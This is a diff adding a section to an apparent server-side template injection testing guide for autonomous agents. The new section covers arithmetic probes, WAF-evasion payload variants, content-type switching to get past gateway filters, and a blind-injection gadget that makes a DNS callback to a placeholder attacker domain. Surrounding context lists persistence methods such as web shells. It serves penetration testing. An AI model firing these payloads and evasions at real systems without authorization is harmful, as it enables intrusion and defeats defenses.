@@ -221,6 +221,49 @@ Handlebars itself is harder (default helpers are restricted), but custom helpers
 - Lateral via internal HTTP — service mesh endpoints reachable from the rendering host
 - Persistence: cron, scheduled task, systemd unit, `~/.ssh/authorized_keys`, web shell in webroot
 
+## Autonomous Metis Tool Orchestration for SSTI
+
+In enterprise applications, WAF rules aggressively filter standard template syntax (`{{...}}`, `${...}`). Autonomous agents must employ mathematical verification, mutation, and zonal transmutation.
+
+### 1. Mathematical Evaluation with `verify_canary_or_math`
+To guarantee zero false positives from coincidental number reflections:
+- Send arithmetic probe `{{ 94817 * 83719 }}` or engine-specific variants (`${ 94817 * 83719 }`, `<%= 94817 * 83719 %>`).
+- Validate the evaluation deterministically:
+  ```json
+  verify_canary_or_math(
+    response_body=resp_text,
+    expr="94817*83719",
+    expected_result="7937984423"
+  )
+  ```
+- The tool confirms arithmetic execution on the backend, ruling out static string reflection.
+
+### 2. Autonomous WAF Evasion Engine
+When `repeat_request` reports `blocked_by_waf: true` on template delimiters:
+- Call `generate_waf_evasion_variants`:
+  ```json
+  generate_waf_evasion_variants(
+    payload="{{7*7}}",
+    vulnerability_type="ssti"
+  )
+  ```
+- Replay evasion variants utilizing:
+  - String concatenation filters: `{{'a'.__class__}}` $\rightarrow$ `{{''['\x5f\x5fclass\x5f\x5f']}}`
+  - Jinja attr filters: `{{request|attr('application')}}`
+  - SpEL class loading indirection: `${T(java.lang.Character).toString(99)}`
+
+### 3. Zonal Transmutation
+- When JSON-based APIs block template syntax at the API gateway layer:
+  - Invoke `repeat_request(request_id, modifications={"transmute_zone": "multipart"})`.
+  - Transmuting to multipart form-data frequently bypasses edge string pattern matching while still populating the backend model.
+
+### 4. Blind SSTI via OAST & Timing Oracles
+- When output is not reflected in the HTTP response:
+  - Invoke `configure_callback_endpoint(protocol="dns")` to generate an out-of-band listener.
+  - Inject DNS lookup gadgets: `{{request.application.__globals__.__builtins__.__import__('socket').gethostbyname('YOUR_CALLBACK_DOMAIN')}}`.
+  - Poll for callback hits using `check_callback_hits(token)`.
+  - Alternatively, inject sleep gadgets and verify timing using `verify_timing_differential`.
+
 ## Testing Methodology
 
 1. **Find templated input** — anywhere a server clearly templated user input (preview panes, email previews, dynamic dashboards, custom fields)
